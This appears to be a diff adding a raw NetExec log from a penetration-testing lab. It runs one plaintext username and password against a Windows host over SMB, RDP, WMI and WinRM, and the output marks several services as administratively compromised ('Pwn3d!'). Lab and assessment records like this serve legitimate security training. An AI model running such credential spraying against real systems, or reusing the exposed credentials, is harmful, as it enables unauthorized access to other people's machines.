@@ -1,0 +1,44 @@
+[2026-11-30 19:00:56]> /usr/bin/nxc smb 192.168.119.95 -u  -p  --timeout 30 --log 2026-11-30_19-00-56.txt
+
+
+[2026-11-30 19:00:57]> /usr/bin/nxc rdp 192.168.119.95 -u Eric.Wallows -p EricLikesRunning800 --local-auth --timeout 30 --log 2026-11-30_19-00-56.txt
+
+
+[2026-11-30 19:00:57]> /usr/bin/nxc smb 192.168.119.95 -u Eric.Wallows -p EricLikesRunning800 -d secura.yzx --timeout 30 --log 2026-11-30_19-00-56.txt
+
+
+[2026-11-30 19:00:57]> /usr/bin/nxc wmi 192.168.119.95 -u Eric.Wallows -p EricLikesRunning800 --local-auth --timeout 30 --log 2026-11-30_19-00-56.txt
+
+
+[2026-11-30 19:00:57]> /usr/bin/nxc rdp 192.168.119.95 -u Eric.Wallows -p EricLikesRunning800 -d secura.yzx --timeout 30 --log 2026-11-30_19-00-56.txt
+
+
+[2026-11-30 19:00:57]> /usr/bin/nxc smb 192.168.119.95 -u Eric.Wallows -p EricLikesRunning800 --local-auth --timeout 30 --log 2026-11-30_19-00-56.txt
+
+
+[2026-11-30 19:00:57]> /usr/bin/nxc wmi 192.168.119.95 -u Eric.Wallows -p EricLikesRunning800 -d secura.yzx --timeout 30 --log 2026-11-30_19-00-56.txt
+
+
+[2026-11-30 19:00:57]> /usr/bin/nxc winrm 192.168.119.95 -u Eric.Wallows -p EricLikesRunning800 --local-auth --timeout 30 --log 2026-11-30_19-00-56.txt
+
+
+[2026-11-30 19:00:57]> /usr/bin/nxc winrm 192.168.119.95 -u Eric.Wallows -p EricLikesRunning800 -d secura.yzx --timeout 30 --log 2026-11-30_19-00-56.txt
+
+2026-11-30 19:00:57 | smb.py:299 - INFO - SMB                      192.168.119.95  445    SECURE           [*] Windows 10 / Server 2019 Build 19041 x64 (name:SECURE) (domain:secura.yzx) (signing:True) (SMBv1:None)
+2026-11-30 19:00:57 | smb.py:474 - INFO - SMB                      192.168.119.95  445    SECURE           [-] secura.yzx\: STATUS_ACCESS_DENIED 
+2026-11-30 19:00:58 | wmi.py:154 - INFO - RPC                      192.168.119.95  135    SECURE           [*] Windows 10 / Server 2019 Build 19041 (name:SECURE) (domain:secura.yzx)
+2026-11-30 19:00:58 | wmi.py:302 - INFO - RPC                      192.168.119.95  135    SECURE           [-] SECURE\Eric.Wallows:EricLikesRunning800 (RPC_S_ACCESS_DENIED)
+2026-11-30 19:00:58 | smb.py:299 - INFO - SMB                      192.168.119.95  445    SECURE           [*] Windows 10 / Server 2019 Build 19041 x64 (name:SECURE) (domain:secura.yzx) (signing:True) (SMBv1:None)
+2026-11-30 19:00:58 | smb.py:299 - INFO - SMB                      192.168.119.95  445    SECURE           [*] Windows 10 / Server 2019 Build 19041 x64 (name:SECURE) (domain:SECURE) (signing:True) (SMBv1:None)
+2026-11-30 19:00:58 | smb.py:474 - INFO - SMB                      192.168.119.95  445    SECURE           [-] SECURE\Eric.Wallows:EricLikesRunning800 STATUS_LOGON_FAILURE 
+2026-11-30 19:00:58 | wmi.py:154 - INFO - RPC                      192.168.119.95  135    SECURE           [*] Windows 10 / Server 2019 Build 19041 (name:SECURE) (domain:secura.yzx)
+2026-11-30 19:00:59 | winrm.py:86 - INFO - WINRM                    192.168.119.95  5985   SECURE           [*] Windows 10 / Server 2019 Build 19041 (name:SECURE) (domain:secura.yzx) 
+2026-11-30 19:00:59 | rdp.py:110 - INFO - RDP                      192.168.119.95  3389   SECURE           [*] Windows 10 or Windows Server 2016 Build 19041 (name:SECURE) (domain:SECURE) (nla:True)
+2026-11-30 19:00:59 | rdp.py:110 - INFO - RDP                      192.168.119.95  3389   SECURE           [*] Windows 10 or Windows Server 2016 Build 19041 (name:SECURE) (domain:secura.yzx) (nla:True)
+2026-11-30 19:00:59 | winrm.py:168 - INFO - WINRM                    192.168.119.95  5985   SECURE           [+] secura.yzx\Eric.Wallows:EricLikesRunning800 (Pwn3d!)
+2026-11-30 19:00:59 | winrm.py:86 - INFO - WINRM                    192.168.119.95  5985   SECURE           [*] Windows 10 / Server 2019 Build 19041 (name:SECURE) (domain:secura.yzx) 
+2026-11-30 19:00:59 | rdp.py:323 - INFO - RDP                      192.168.119.95  3389   SECURE           [-] SECURE\Eric.Wallows:EricLikesRunning800 (STATUS_LOGON_FAILURE)
+2026-11-30 19:00:59 | winrm.py:186 - INFO - WINRM                    192.168.119.95  5985   SECURE           [-] SECURE\Eric.Wallows:EricLikesRunning800
+2026-11-30 19:00:59 | smb.py:458 - INFO - SMB                      192.168.119.95  445    SECURE           [+] secura.yzx\Eric.Wallows:EricLikesRunning800 (Pwn3d!)
+2026-11-30 19:00:59 | wmi.py:310 - INFO - WMI                      192.168.119.95  135    SECURE           [+] secura.yzx\Eric.Wallows:EricLikesRunning800 (Pwn3d!)
+2026-11-30 19:01:00 | rdp.py:307 - INFO - RDP                      192.168.119.95  3389   SECURE           [+] secura.yzx\Eric.Wallows:EricLikesRunning800 (Pwn3d!)
